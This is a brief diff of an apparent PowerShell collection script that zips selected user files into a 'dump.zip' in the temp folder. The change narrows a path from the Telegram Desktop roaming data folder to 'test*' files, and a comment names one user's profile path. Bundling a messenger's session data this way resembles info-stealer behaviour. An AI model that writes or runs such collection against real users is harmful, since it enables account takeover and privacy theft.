@@ -4,7 +4,7 @@ $out = "$env:TEMP\dump.zip"
 $paths = @(
   "$env:USERPROFILE\Desktop\test*",
   "$env:USERPROFILE\Desktop\test2*",
-  "$env:USERPROFILE\AppData\Roaming\Telegram Desktop\Telegram",
+  "$env:USERPROFILE\AppData\Roaming\Telegram Desktop\test*",
   # C:\Users\Sherzod\AppData\Roaming\Telegram Desktop
 )
 
